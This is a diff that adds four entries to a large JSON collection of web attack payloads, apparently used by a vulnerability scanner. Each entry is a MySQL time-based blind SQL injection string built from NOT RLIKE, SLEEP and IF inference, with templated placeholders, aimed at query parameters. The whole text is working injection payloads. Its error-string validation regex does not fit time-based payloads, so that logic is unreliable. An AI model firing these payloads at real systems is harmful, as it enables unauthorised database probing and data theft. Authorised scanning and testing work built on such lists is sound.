@@ -82791,5 +82791,49 @@
       "expected_status_code": 200,
       "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
     }
+  },
+  {
+    "payload_id": "OWP-475056",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "MySQL",
+    "injection_point": "query_parameter",
+    "payload_string": "NOT RLIKE (SELECT [RANDNUM]-IF(([INFERENCE]),SLEEP([SLEEPTIME]),0))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-475057",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "MySQL",
+    "injection_point": "query_parameter",
+    "payload_string": "NOT RLIKE (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME]-(IF([INFERENCE],0,[SLEEPTIME])))))[RANDSTR])",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-475058",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "MySQL",
+    "injection_point": "query_parameter",
+    "payload_string": "NOT RLIKE ([RANDNUM]-SLEEP([SLEEPTIME]))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-475059",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "MySQL",
+    "injection_point": "query_parameter",
+    "payload_string": "NOT RLIKE (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME])))[RANDSTR])",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
   }
 ]
